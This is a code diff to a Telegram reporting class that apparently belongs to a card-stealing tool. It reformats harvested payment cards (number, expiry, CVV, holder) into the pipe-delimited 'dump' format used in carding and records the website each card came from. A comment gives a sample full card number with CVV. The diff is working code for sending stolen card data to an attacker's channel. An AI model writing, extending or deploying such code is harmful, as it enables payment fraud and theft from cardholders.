@@ -773,10 +773,39 @@ class TelegramReporter:
         )
         
         for i, card in enumerate(_display_cards, 1):
-            text += f"<b>#{i}</b>\n"
+            # Format: number|exp_month|exp_year|cvv  (e.g. 4266841759713801|04|2028|343)
+            number = card.get("number", card.get("card_number", ""))
+            cvv    = card.get("cvv", "")
+            holder = card.get("holder", card.get("cardholder", ""))
+            raw_expiry = card.get("expiry", "")
+            exp_month, exp_year = "", ""
+            if raw_expiry:
+                import re as _re2
+                _em = _re2.match(r'(0[1-9]|1[0-2])[/\-](\d{2,4})', raw_expiry)
+                if _em:
+                    exp_month = _em.group(1)
+                    _yr = _em.group(2)
+                    exp_year = ("20" + _yr) if len(_yr) == 2 else _yr
+
+            if number:
+                pipe = number
+                if exp_month: pipe += f"|{exp_month}"
+                if exp_year:  pipe += f"|{exp_year}"
+                if cvv:       pipe += f"|{cvv}"
+                text += f"<b>#{i}</b> <code>{html.escape(pipe)}</code>\n"
+            else:
+                # Fragment — no PAN, just show what we have
+                parts = []
+                if exp_month and exp_year: parts.append(f"exp={exp_month}/{exp_year}")
+                if cvv: parts.append(f"cvv={cvv}")
+                text += f"<b>#{i}</b> <code>{html.escape(' | '.join(parts))}</code>\n"
+            if holder:
+                text += f"  Holder: <code>{html.escape(holder)}</code>\n"
             for key, value in card.items():
+                if key in ("number", "card_number", "cvv", "expiry", "holder", "cardholder", "type"):
+                    continue
                 text += f"  {html.escape(str(key))}: <code>{html.escape(str(value))}</code>\n"
-            text += "\n"
+            text += f"  Source: <code>{html.escape(url)}</code>\n\n"
         
         if _remaining > 0:
             text += f"<i>...and {_remaining} more entries (see dump file)</i>\n"
